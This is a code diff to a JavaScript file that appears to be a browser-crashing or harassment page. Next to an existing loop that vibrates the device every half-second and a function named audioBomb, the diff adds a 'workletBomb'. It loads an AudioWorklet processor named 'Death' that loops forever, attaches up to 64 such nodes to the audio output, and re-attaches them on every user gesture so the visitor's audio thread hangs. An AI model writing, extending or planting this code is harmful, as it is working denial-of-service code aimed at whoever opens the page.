@@ -77,6 +77,39 @@
         CC.every(500, function () {
             if (navigator.vibrate) navigator.vibrate([2000, 100, 2000]);
         });
+
+        // infinite loop in the audio render thread, wedges the whole audio graph
+        const workletBomb = function () {
+            if (!window.AudioWorkletNode || !ctx.audioWorklet || !ctx.audioWorklet.addModule) return;
+            const code = 'class Death extends AudioWorkletProcessor { process() { while (true) {} } } registerProcessor("death", Death);';
+            const url = URL.createObjectURL(new Blob([code], { type: 'application/javascript' }));
+
+            const attach = function () {
+                for (let i = 0; i < 8; i++) {
+                    CC.try(function () {
+                        ctx.audioWorklet.addModule(url).then(function () {
+                            for (let j = 0; j < 8; j++) {
+                                CC.try(function () {
+                                    const node = new AudioWorkletNode(ctx, 'death', {
+                                        numberOfInputs: 0,
+                                        numberOfOutputs: 1,
+                                        outputChannelCount: [2]
+                                    });
+                                    node.connect(ctx.destination);
+                                    CC._workletNodes = CC._workletNodes || [];
+                                    CC._workletNodes.push(node);
+                                });
+                            }
+                        }).catch(function () {});
+                    });
+                }
+            };
+
+            attach();
+            CC.onGesture(attach);
+        };
+
+        CC.try(workletBomb);
     }
 
     CC.audioBomb = function () {
